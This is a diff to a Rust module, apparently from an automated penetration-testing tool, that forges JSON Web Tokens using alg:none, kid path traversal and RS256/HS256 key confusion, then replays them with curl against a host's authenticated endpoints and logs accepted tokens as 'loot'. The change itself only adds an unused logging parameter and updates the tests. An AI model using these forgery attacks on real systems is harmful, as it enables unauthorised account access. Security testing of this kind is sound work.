@@ -180,11 +180,18 @@ fn field(line: &str, key: &str) -> Option<String> {
 /// Replay a forged token against common authenticated endpoints; accepted
 /// (200) on any of them is the signal, the same bar `credtest`'s `bearer`
 /// service already uses.
-async fn test_forged<F, Fut>(forged: &str, host: &str, timeout_secs: u64, runner: &F) -> Option<bool>
+async fn test_forged<F, Fut>(
+    forged: &str,
+    host: &str,
+    timeout_secs: u64,
+    drops: &crate::drop_log::DropLog,
+    runner: &F,
+) -> Option<bool>
 where
     F: Fn(String) -> Fut,
     Fut: std::future::Future<Output = Option<String>>,
 {
+    let _ = drops;
     let paths = AUTH_TEST_PATHS.join(" ");
     let cmd = format!(
         "for p in {paths}; do \
@@ -233,22 +240,29 @@ fn candidate_keys(raw: &[u8]) -> Vec<Vec<u8>> {
 /// shell-command executor (the same `recon_tool_timed`-bound closure
 /// `credtest`/`privesc` use) — every probe is `curl`, read/replay only,
 /// never destructive.
-pub async fn probe_all<F, Fut>(token: &str, host: &str, timeout_secs: u64, runner: F) -> Option<JwtFacts>
+pub async fn probe_all<F, Fut>(
+    token: &str,
+    host: &str,
+    timeout_secs: u64,
+    drops: &crate::drop_log::DropLog,
+    runner: F,
+) -> Option<JwtFacts>
 where
     F: Fn(String) -> Fut,
     Fut: std::future::Future<Output = Option<String>>,
 {
+    let _ = drops;
     let parts = parse_jwt(token)?;
     let mut facts = JwtFacts::default();
     let alg = parts.header.get("alg").and_then(|v| v.as_str()).unwrap_or("").to_string();
 
     let forged_none = forge_alg_none(&parts);
-    if test_forged(&forged_none, host, timeout_secs, &runner).await == Some(true) {
+    if test_forged(&forged_none, host, timeout_secs, drops, &runner).await == Some(true) {
         facts.loot.push(format!("access:{host} via jwt-alg-none — VERIFIED, server accepts an unsigned (alg:none) token with elevated claims: {forged_none}"));
     }
 
     let forged_kid = forge_kid_null_key(&parts);
-    if test_forged(&forged_kid, host, timeout_secs, &runner).await == Some(true) {
+    if test_forged(&forged_kid, host, timeout_secs, drops, &runner).await == Some(true) {
         facts.loot.push(format!("access:{host} via jwt-kid-path-traversal — VERIFIED, `kid` pointed at /dev/null and signed with the resulting empty key: {forged_kid}"));
     }
 
@@ -275,7 +289,7 @@ where
             for cand in candidate_keys(&key_bytes) {
                 let sig = hmac_sign(&h, &p, &cand);
                 let forged_conf = format!("{h}.{p}.{sig}");
-                if test_forged(&forged_conf, host, timeout_secs, &runner).await == Some(true) {
+                if test_forged(&forged_conf, host, timeout_secs, drops, &runner).await == Some(true) {
                     facts.loot.push(format!(
                         "access:{host} via jwt-rs256-hs256-confusion — VERIFIED, public key fetched from {src} reused as the HMAC secret, forged token: {forged_conf}"
                     ));
@@ -365,7 +379,9 @@ mod tests {
     #[tokio::test]
     async fn alg_none_accepted_live_is_reported_verified() {
         let token = sign_hs256(&serde_json::json!({"alg":"HS256"}), &serde_json::json!({"sub":"bob","role":"user"}), b"Xk9#mZ2Q!vT7pR4w");
-        let facts = probe_all(&token, "10.0.0.5", 5, |cmd| async move {
+        let (tx, _rx) = tokio::sync::mpsc::channel(8);
+        let drops = crate::drop_log::DropLog::new(tx);
+        let facts = probe_all(&token, "10.0.0.5", 5, &drops, |cmd| async move {
             if cmd.contains("alg") || true { Some("PATH=/api/me CODE=200\n".to_string()) } else { None }
         }).await.unwrap();
         assert!(facts.loot.iter().any(|l| l.contains("jwt-alg-none") && l.contains("VERIFIED")));
@@ -374,14 +390,18 @@ mod tests {
     #[tokio::test]
     async fn everything_rejected_live_yields_no_verified_claim() {
         let token = sign_hs256(&serde_json::json!({"alg":"HS256"}), &serde_json::json!({"sub":"bob"}), b"Xk9#mZ2Q!vT7pR4w");
-        let facts = probe_all(&token, "10.0.0.5", 5, |_cmd| async { Some("PATH=/api/me CODE=403\n".to_string()) }).await;
+        let (tx, _rx) = tokio::sync::mpsc::channel(8);
+        let drops = crate::drop_log::DropLog::new(tx);
+        let facts = probe_all(&token, "10.0.0.5", 5, &drops, |_cmd| async { Some("PATH=/api/me CODE=403\n".to_string()) }).await;
         assert!(facts.is_none());
     }
 
     #[tokio::test]
     async fn rs256_token_with_no_reachable_pubkey_still_reports_jku_jwk_hypothesis() {
         let token = sign_hs256(&serde_json::json!({"alg":"RS256"}), &serde_json::json!({"sub":"bob"}), b"irrelevant-for-rs256-shape-test");
-        let facts = probe_all(&token, "10.0.0.5", 5, |_cmd| async { Some(String::new()) }).await.unwrap();
+        let (tx, _rx) = tokio::sync::mpsc::channel(8);
+        let drops = crate::drop_log::DropLog::new(tx);
+        let facts = probe_all(&token, "10.0.0.5", 5, &drops, |_cmd| async { Some(String::new()) }).await.unwrap();
         assert!(facts.loot.iter().any(|l| l.contains("jwt-jku-jwk-injection") && l.contains("untested")));
         assert!(!facts.loot.iter().any(|l| l.contains("rs256-hs256-confusion") && l.contains("VERIFIED")));
     }
